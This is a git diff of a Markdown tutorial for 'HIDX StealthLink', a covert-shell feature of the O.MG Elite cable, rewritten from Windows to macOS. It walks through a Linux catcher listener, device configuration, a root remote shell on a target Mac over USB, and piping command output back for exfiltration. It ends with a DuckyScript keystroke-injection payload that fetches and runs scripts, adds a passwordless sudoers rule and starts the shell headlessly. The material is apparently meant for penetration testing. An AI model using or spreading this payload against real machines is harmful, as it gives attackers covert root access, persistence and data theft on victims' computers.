@@ -1,135 +1,166 @@
-# HIDX StealthLink - Windows Python Interactive Shell
+# HIDX StealthLink - macOS Interactive Shell
 
-- [HIDX StealthLink - Windows Python Interactive Shell](#hidx-stealthlink---windows-python-interactive-shell)
+- [HIDX StealthLink - macOS Interactive Shell](#hidx-stealthlink---macos-interactive-shell)
   - [1. Getting Started](#1-getting-started)
-  - [2. Deploy the Universal Python Listener the follow these steps:](#2-deploy-the-universal-python-listener-the-follow-these-steps)
-  - [3. Configuring the O.MG Device](#3-configuring-the-omg-device)
-  - [4. Setting up the payload](#4-setting-up-the-payload)
-  - [5. Preparing the Host](#5-preparing-the-host)
-  - [8. Connecting to the shell](#8-connecting-to-the-shell)
-
+  - [2. Configure Catcher Server](#2-configure-catcher-server)
+  - [3. Configure O.MG Device](#3-configure-omg-device)
+    - [Configure HIDX](#configure-hidx)
+    - [Configure WiFi](#configure-wifi)
+  - [4. Testing on Target Host](#4-testing-on-target-host)
+  - [5. Connecting to the Shell](#5-connecting-to-the-shell)
+  - [6. Exfiltration from Shell (Tool)](#6-exfiltration-from-shell-tool)
+  - [6. Automating with a Stage 1 Payload](#6-automating-with-a-stage-1-payload)
 
 ## 1. Getting Started
- - You will need an O.MG Elite Device running the latest v3 firmware.
- - This example will require a Linux system for the catcher host. Please see `Step 2`
- - This tutorial assumes that the O.MG Elite Device will be configured in `Station` mode, [instructions can be found here](https://github.com/O-MG/O.MG-Firmware/wiki#flash-the-omg-device). 
- - A wireless router that can talk to the WiFi Interface of the O.MG Device
+What you will need:
+- A Linux "Catcher" server running `Python3`.
+- A macOS "Target" host.
+- A O.MG Elite Device running the the latest v3 Firmware.
+- A Wireless Network accessible to both the O.MG Device and Linux "Catcher" server.
 
-![Device Connection Flow](https://i.imgur.com/ahTZIH9.png)
+![image](https://github.com/O-MG/O.MG-Firmware/assets/68128502/9a8e1360-07b7-4320-ac05-a4054022877f)
 
-## 2. Deploy the Universal Python Listener on the Catcher Server the follow these steps:
- - We will be using a Linux system to act as the Catcher Host. In this guide we will be using `Ubuntu 22.04` for this guide. 
-   - Installing or setting up a Linux system is not covered here. 
- - Make sure the desired port can be used. _You may need to adapt your firewall settings_
-    For example if we use TCP Port 1234, you run the following `iptables` command:
-    ```bash
-    sudo iptables -I INPUT -m tcp -p tcp --dport 1234 -j ACCEPT
-    ```
- - Ensure Python3 and screeen is installed by doing:
-   ```bash
-   sudo apt update
-   sudo apt install -y python3 python3-pip screen
-   ```
- - Confirm Python3 is installed and version is **greater or equal to 3.8**:
-   ```bash
-   $python3 --version
-   Python 3.11.4
-   ```
- - Download the Universal Python Client Listenenamed `stealthlink-client-universal.py` from the [O.MG Firmware Repo HIDX Folder](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX/python).
-   - Note: To Download directly to your server click `Raw` you will directed to the raw github content page: `https://raw.githubusercontent.com/O-MG/O.MG-Firmware/beta/tools/HIDX/python/stealthlink-client-universal.py`. Copy this URL
-   - On the Linux system you will be using type the following
-     ```bash
-     wget https://raw.githubusercontent.com/O-MG/O.MG-Firmware/beta/tools/HIDX/python/stealthlink-client-universal.py
-     ```
- - Once you've downloaded the Universal Client, it is time to launch it. Start by opening screen by typing the command:
-   ```bash
-   screen
-   ```
- - Once screen is launched it will open a new shell type the following:
-   ```bash
-   python3 stealthlink-client-universal.py 0.0.0.0 1234
-   ```
-   Note: This instructs the client to listen on all addresses on port TCP 1234
-   
- - If successful, the listener should be running and you are able to interact with clients once they connect. You should see the following message if successfully launched
-   ```
-   Server Listening on 0.0.0.0:1234
-   ```
-   Once a client connects you should see:
-   ```
-   Client connected from 1.2.3.4:37481
-   ```
- - To disconnect from screen do the following key combination: `Ctrl+A+D`. (note: To reattach type `screen -x`)
- 
-### Information Gathered:
+## 2. Configure Catcher Server
+- Please ensure that you have a Linux server with Python3 installed, and connected to your network.
+  This will serve as our "Catcher" server.
+  You will need to have a minimal understanding of Linux and the Terminal.
+- Please note the IP Address of your Linux server, as you will need this later in [Step 3]((#3-configure-omg-device)).
+  You can get this via the command: 
+  `ip addr list`
+- Verify that your Linux server has Python3 installed, via the command: 
+  `python3 --version`
+- If your Linux server does not yet have Python3 installed, you may be able to install it via the command: 
+  `sudo apt install -y python3 python3-pip`
+  (Note: If this does not work, please review how to install software on your choice of Linux distribution.)
+- Download the following script to your server, via the command: 
+  `curl -O https://raw.githubusercontent.com/O-MG/O.MG-Firmware/beta/tools/HIDX/python/stealthlink-client-universal.py`
+- You may now start the server, via the command: 
+  `python3 ./stealthlink-client-universal.py 0.0.0.0 1234`
+- You should now see the following message to show the server has started: 
+  `Server Listening on 0.0.0.0:1234`
+- Later in Step 3, after the O.MG Device connects to your "Catcher" server, you should see a similar message to the following:     
+  `Client connected from: 192.168.1.151:9134`
 
-Make sure to copy the IP address of the catcher system! 
+## 3. Configure O.MG Device
+Please ensure that you have an O.MG Elite Device running the the latest v3 Firmware. If you are not sure, please update your O.MG Device via the [WebFlasher](https://o-mg.github.io/WebFlasher/).
 
-## 3. Configuring the O.MG Device
-- Browse the web administration page and navigate to the ⛭Settings menu and select `USB` tab
-- Take note of the VID and PID values you assigned to your device, as you will need them in a moment. 
-_Note: Default is Vendor ID is `D3C0` and Product ID is `D34D`_
--  Scroll down to the HIDX Settings section and configure the desired IP and Port. Use the  IP of the device macOS system created above.
-_Note: You must use a valid IPv4 address and TCP Port which the O.MG device can connect to_
-- Click the "Change Settings" button
-- Toggle on `HIDX TCP`
-- Toggle on `HIDX AutoStart at Boot`
- 
-**Your cable is configured for "HIDX Stealth Link: Covert Proxy" usage...**
+Connect to the WebUI of the O.MG Elite device, and click on the About button in the header bar of the page and ensure you see "Elite" in the about page.
 
-### Information Gathered: 
+### Configure HIDX 
 
-Ensure you copy the VENDOR and PRODUCT IDs! 
+First, you should configure your `HIDX Settings`.
 
-### Visual Example of Configuration:
+Within the O.MG WebUI Header Bar, click on the Settings button, and then the USB button beneath.
 
-![OMG Settings HIDX Options](https://i.imgur.com/mv6c8g0.png)
+Within the section: `HIDX Settings`:
+- Enter the Linux "Catcher" server IP Address obtained in `Step 2`
+- Enter the Server Port Number: `1234`
+- Click on the `HIDX AutoStart on Boot` button
+- Click `Change Settings`
+
+<img width="269" alt="omg-webui-settings-usb" src="https://github.com/O-MG/O.MG-Firmware/assets/68128502/8031c583-02f2-4680-b4b0-1f6614949156">
+
+### Configure WiFi
+
+You should configure your O.MG Device to connect via Station Mode to your Wireless Network.
+- Within the Settings Menu, click on the NET button.
+- Change the WiFi Mode to Station.
+- Enter your Wireless Network's SSID and Password.
+- Click "Change Settings"
+
+<img width="269" alt="omg-webui-settings-net" src="https://github.com/O-MG/O.MG-Firmware/assets/68128502/30444d30-d21c-4efb-b1ef-862f06a3331b">
+
+Your O.MG Device will now reboot, and will attempt to join your Wireless Network. At this point, on the Linux "Catcher" server, you should see a message in your Terminal similar to this:
+`Client connected from: 192.168.1.151:9134`
 
 
-## 4. Setting up the payload
+## 4. Testing on Target Host
+For this step, we will manually setup the Target Host to get a feel for how everything should work. Later, we will automate this process with a payload. 
 
-There are multiple ways to deploy or deliver the payload to the target host, described here is taking the script and converting it to DuckyScript3-Style Syntax. . Our proof of concept, written in Python, can be downloaded here [`stealthlink-host-universal.py PoC`](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/stealthlink-host-universal.py). We will be running it directly.
+For this tutorial we'll be using macOS 13.5 Ventura installed with `brew` installed (https://brew.sh/)
 
-
-
-
-## 5. Preparing the Host
-
-For this tutorial we'll be presuming macOS 12 or greater and that [homebrew](https://brew.sh/) is installed.
-
+- We will need to download the script from [https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/hidxshell.py](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/hidxshell.py)
+  You will need to locate the download file and place it in directory (from this example `/root/payload`, not covered here)
 - Install python3 by running
-  ```brew install python3
+  ```python
+  sudo brew update
+  sudo brew install python3
+  ```
+- Create the directory `~/payload` and enter the directory:
+  ```bash
+  mkdir ~/payload
+  cd ~/payload/
   ```
 - Create a Virtual Environment
   ```bash
-  mkdir ~/payload
-  python3 -m venv ~/payload/.venv
-  source ~/payload/.venv/bin/activate
+  pip3 install libusb_package pyusb
   ```
-- Download the script:
+- Finally to run the python tool (remember we must be root to launch this!)
   ```bash
-  wget https://raw.githubusercontent.com/O-MG/O.MG-Firmware/beta/tools/HIDX/python/stealthlink-host-universal.py 
+  wget <URL HERE>
+  sudo python3 hidxshell.py
   ```
-- Finally, run the python tool:
+  You should see the following within your Terminal window:
   ```
-  sudo python3 stealthlink-host-universal.py
+  <DEVICE ID d3c0:d34d on Bus 020 Address 011>
+  Found and Connecting to Device: VendorID=0xd3c0 (54208), ProductID=0xd34d (54093). [R:8/S:8]
   ```
 
-## 8. Connecting to the shell
+Now, your macOS device has initiated a Remote Shell via the O.MG Device over USB, and can be accessed by returning to the Linux "Catcher" server.
 
-- Once the payload has been exceuted on the target host, go back to the listener host as describe in step 2.
-- If successful, the listener should be running and you are able to interact with clients once they connect. You should see the following message if successfully launched
-  ```
-  Server Listening on 0.0.0.0:1234
-  ```
-  Once a client connects you should see:
-  ```
-  Client connected from 1.2.3.4:37481
-  ```
-- You now may run `sh` commands on the host
-- For example some commands you can run:
-  ```
-  ip addr
-  whoami
-  ls
-  ```
+
+## 5. Connecting to the Shell
+Go back to the Linux "Catcher" server, and the Python3 terminal window.
+
+You should now see the following:
+```
+!!!! Client connected from 192.168.1.151:9134
+HIDX Shell (type '%quit' to exit)
+$
+```
+
+You can now enter a command within this Terminal window, and it will execute on the macOS host.
+
+```
+$ whoami
+root
+```
+
+## 6. Exfiltration from Shell (Tool)
+It is possible to utilize the same tool to exfiltrate instead of launch an interactive shell. You will need to launch the commands as root. To do this you simply pipe the output of a desired command:
+
+```bash
+sudo -i # if needed to be root
+ls | python3 hidxshell.py
+```
+No output will be returned, however on the Linux "Catcher" server the data will be returned back.
+
+
+## 6. Automating with a Stage 1 Payload
+This needs to be launched from a root shell. A standard user with sudo will cause a sudo prompt which may cause issues, to avoid this run sudo before hand if you need a standard user.
+
+```
+DUCKY_LANG US
+DELAY 2000
+META SPACE
+DELAY 500
+STRINGLN terminal
+DELAY 500
+STRINGLN nano ./setup.sh
+DELAY 1000
+STRINGLN #!/bin/sh
+STRINGLN /bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"
+STRINGLN brew install python3 python3-pip
+STRINGLN python3 -m ensurepip
+STRINGLN mkdir ~/payload && cd ~/payload/
+STRINGLN pip3 install libusb_package pyusb
+STRINGLN echo '%admin ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers.d/hxs
+STRINGLN wget https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/hidxshell.py
+CTRL x
+STRINGLN y
+STRINGLN chmod +x setup.sh && ./setup.sh && rm ./setup.sh
+DELAY 2000
+STRINGLN screen -dmS hxs python3 hidxshell.py
+```
+
+This will launch a screen session headlessly. From here you can follow the previous section on connecting to the shell interactively. 
